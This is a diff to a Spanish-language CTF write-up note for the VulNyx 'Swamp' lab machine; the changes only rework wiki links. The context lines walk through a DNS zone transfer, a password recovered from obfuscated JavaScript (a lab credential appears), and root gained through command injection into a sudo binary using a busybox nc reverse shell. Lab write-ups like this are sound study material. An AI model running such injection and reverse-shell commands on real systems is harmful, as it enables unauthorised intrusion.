@@ -24,7 +24,7 @@ Máquina **Swamp** de VulNyx (Linux, Fácil). Cadena **web → root**: una **tra
 
 ## Foothold — AXFR → JS ofuscado
 
-> **Técnica:** [[MOC - DNS]] · [[DNS - transferencia de zona (AXFR)]] · [[JavaScript ofuscado - deobfuscation]]
+> **Técnica:** [[DNS - matriz de referencia]] · [[JavaScript ofuscado - deobfuscation]]
 >
 > 1. `dig axfr swamp.nyx @<ip>` → **AXFR permitida** (`allow-transfer { any; }`) → subdominios. El útil: `farfaraway.swamp.nyx`.
 > 2. `script.min.js` está **ofuscado** (packer). Lo paso por un unpacker + beautify → entre el ruido: `Password: c2hyZWs6...` (base64) → `shrek:putopesaoelasno`.
@@ -34,7 +34,7 @@ Máquina **Swamp** de VulNyx (Linux, Fácil). Cadena **web → root**: una **tra
 
 ## Root — command injection en binario de sudo
 
-> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (sudo) · [[MOC - Command injection]] · [[Command injection - matriz de referencia]]
+> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (sudo) · [[MOC - Command injection]]
 >
 > 1. `sudo -l` → `NOPASSWD: /home/shrek/header_checker`. El binario corre `curl -I ... <url>` sin sanear la URL.
 > 2. **Inyección:** `sudo ./header_checker --url "google.es; busybox nc <ip> 4444 -e sh"` → el `; ` encadena mi comando como root.
@@ -45,7 +45,7 @@ Máquina **Swamp** de VulNyx (Linux, Fácil). Cadena **web → root**: una **tra
 
 ## Qué me llevo
 
-- [ ] Técnicas que alimenta este box → [[DNS - transferencia de zona (AXFR)]] · [[JavaScript ofuscado - deobfuscation]] · [[Command injection - matriz de referencia]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnyx-swamp`)
+- [ ] Técnicas que alimenta este box → [[DNS - matriz de referencia]] · [[JavaScript ofuscado - deobfuscation]] · [[MOC - Command injection]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnyx-swamp`)
 - [ ] Candidato a fila de matriz (`[[Enumeración de privesc Linux - matriz de referencia]]`): **binario de sudo escribible por el usuario** → borrarlo y reemplazarlo (dueño del directorio). Variante del command injection.
 
 ## Notas
